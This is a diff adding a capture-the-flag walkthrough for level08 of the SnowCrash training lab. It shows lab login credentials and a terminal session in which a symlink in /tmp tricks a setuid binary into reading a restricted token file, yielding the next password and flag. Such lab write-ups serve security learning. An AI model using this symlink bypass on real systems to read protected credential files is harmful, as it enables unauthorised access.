@@ -1,0 +1,49 @@
+#log with SSH on localhost or IP shown on network
+ssh level08@127.0.0.1 -p 4242
+
+# LOGIN
+Login: level08
+password : fiumuikeil55xe9cu4dood66h
+
+#Find password then login on flagXX and getflag
+su flag08
+getflag
+
+#get the token given for next lvl password
+
+***********************************
+
+level08@SnowCrash:~$ groups
+level08 users
+
+level08@SnowCrash:~$ users
+level04 level07
+
+level08@SnowCrash:~$ ls -l
+total 16
+-rwsr-s---+ 1 flag08 level08 8617 Mar  5  2016 level08
+-rw-------  1 flag08 flag08    26 Mar  5  2016 token
+
+# Limited access to token for flag08
+level08@SnowCrash:~$ cat token
+cat: token: Permission denied
+
+#Check the exe
+level08@SnowCrash:~$ ./level08
+./level08 [file to read]
+
+# Add a sym link to the restricted file from an authorized folder to execute with ./level08 rights
+ln -s ~/token /tmp/link
+
+level08@SnowCrash:~$ ./level08 /tmp/link
+quif5eloekouj29ke0vouxean
+
+#get flag
+level08@SnowCrash:~$ su flag08
+Password: quif5eloekouj29ke0vouxean
+
+flag08@SnowCrash:~$ getflag
+Check flag.Here is your token : 25749xKZ8L7DkSCwJkT9dyv6f
+
+# switch level to 09 :
+su level09
